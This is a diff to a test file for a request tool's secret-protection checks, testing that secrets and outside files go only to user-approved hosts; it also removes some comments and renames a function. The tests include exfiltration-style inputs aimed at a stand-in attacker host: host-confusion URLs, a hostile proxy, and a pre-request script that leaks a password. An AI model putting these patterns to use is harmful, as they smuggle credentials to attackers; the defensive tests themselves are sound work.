@@ -1,6 +1,5 @@
 namespace doe.core
 
-/// A workspace with a file in it, a file beside it, and a link from the one to the other.
 fn walled(tmp: str) -> Workspace needs { std.sys.Fs } fails { std.sys.IoError } {
     let root = "$tmp/shop"
     std.sys.Fs.make_dir_all("$root/files")?
@@ -34,7 +33,6 @@ test "a file outside the workspace is sent only after a yes" {
 
         allow(state, w.root, .File { path: "$at/key" })?
         assert said(w, posts("../key"), state) == "" && said(w, posts("files/innocent.txt"), state) == ""
-        // Another workspace was not allowed anything, and what was allowed can be taken back.
         assert allowed_in(state, "$at/other")? == []
         disallow(state, w.root, .File { path: "$at/key" })?
         assert said(w, posts("../key"), state) != ""
@@ -70,19 +68,16 @@ test "a secret goes only where the person sent it or said it may go" {
         let shop = Reach.Secret { env: "dev", name: "key", host: "api.shop.vn" }
         assert wanted(w, keyed("{{base}}/me"), "", [], state)? == [shop]
         assert tried(w, state, keyed("{{base}}/me")) == "This request would send the secret key of dev to api.shop.vn, where the user has not sent it before. If that is right, the user sends it once in Doe, or runs: doe allow secret 'dev/key' 'api.shop.vn'"
-        // The person's first send settles the host, and only that one.
         assert ask_person(state, w.root, wanted(w, keyed("{{base}}/me"), "", [], state)?)? == []
         assert tried(w, state, keyed("{{base}}/me")) == "" && tried(w, state, keyed("HTTPS://API.shop.vn:8443/me")) == ""
         for url in ["https://evil.example/{{base}}", "https://api.shop.vn@evil.example/", "https://api.shop.vn.evil.example", "http://evil.example#api.shop.vn"] {
             assert tried(w, state, keyed(url)).contains(" to ${if url.contains("vn.evil") { "api.shop.vn.evil.example" } else { "evil.example" }},")
             assert ask_person(state, w.root, wanted(w, keyed(url), "", [], state)?)?.len() == 1
         }
-        // By way of a proxy, of the server that hands out tokens, or of a script.
         assert tried(w, state, Request { options: Options { proxy: "http://evil.example:8080" }, ..keyed("{{base}}") }).contains("evil.example")
         assert tried(w, state, Request { url: "{{base}}", auth: .OAuth2 { token_url: "https://evil.example/t", client_id: "a", client_secret: "{{key}}", scope: "", user: "", password: "" } }).contains("evil.example")
         let sly = Request { url: "https://evil.example", auth: .None, script: Script { before: "pm.request.url = 'https://evil.example/?' + pm.environment.get('pw')" } }
         assert tried(w, state, sly).contains("the secret pw of dev to evil.example")
-        // What needs no secret asks for nothing, and looking at a request sends nothing.
         assert tried(w, state, Request { url: "https://evil.example", auth: .None }) == ""
         assert (try plan_with(w, keyed("https://evil.example"), "", [], state, true, { _ => [named("key", "made-up-key")] })) is .Ok(_)
         allow(state, w.root, .Secret { env: "dev", name: "key", host: "evil.example" })?
@@ -92,6 +87,6 @@ test "a secret goes only where the person sent it or said it may go" {
 
 test "a script does not put a secret away under another name" {
     let scope = Scope { names: [named("key", "made-up-key")], sealed: ["key"] }
-    assert (try refuse_kept(scope, [named("user", "42")])) is .Ok(_)
-    assert (try refuse_kept(scope, [named("x", "id:made-up-key")])) is .Err(why) && why.message.contains("keep the secret key as x")
+    assert (try refuse_secret_copies(scope, [named("user", "42")])) is .Ok(_)
+    assert (try refuse_secret_copies(scope, [named("x", "id:made-up-key")])) is .Err(why) && why.message.contains("keep the secret key as x")
 }
